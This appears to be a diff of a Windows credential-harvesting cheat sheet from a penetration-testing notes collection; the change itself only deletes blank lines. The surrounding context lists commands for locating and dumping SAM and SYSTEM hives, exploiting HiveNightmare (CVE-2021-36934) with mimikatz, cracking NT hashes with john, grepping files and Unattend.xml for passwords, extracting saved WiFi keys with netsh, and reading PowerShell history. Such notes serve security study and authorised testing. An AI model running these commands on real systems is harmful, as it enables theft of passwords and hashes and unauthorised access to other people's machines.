@@ -1,7 +1,6 @@
 # 2. Credential Harvesting
 
 #### SAM and SYSTEM Files
-
 ```powershell
 # SAM file locations
 %SYSTEMROOT%\repair\SAM
@@ -22,7 +21,6 @@ john --format=NT sam.txt
 ```
 
 #### HiveNightmare (CVE-2021-36934)
-
 ```powershell
 # Check vulnerability
 icacls C:\Windows\System32\config\SAM
@@ -35,7 +33,6 @@ mimikatz> lsadump::sam /system:\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\W
 ```
 
 #### Search for Passwords
-
 ```powershell
 # Search file contents
 findstr /SI /M "password" *.xml *.ini *.txt
@@ -61,7 +58,6 @@ where /R C:\ *.ini
 ```
 
 #### Unattend.xml Credentials
-
 ```powershell
 # Common locations
 C:\unattend.xml
@@ -78,7 +74,6 @@ echo "U2VjcmV0U2VjdXJlUGFzc3dvcmQxMjM0Kgo=" | base64 -d
 ```
 
 #### WiFi Passwords
-
 ```powershell
 # List profiles
 netsh wlan show profile
@@ -91,7 +86,6 @@ for /f "tokens=4 delims=: " %a in ('netsh wlan show profiles ^| find "Profile "'
 ```
 
 #### PowerShell History
-
 ```powershell
 # View PowerShell history
 type %userprofile%\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt
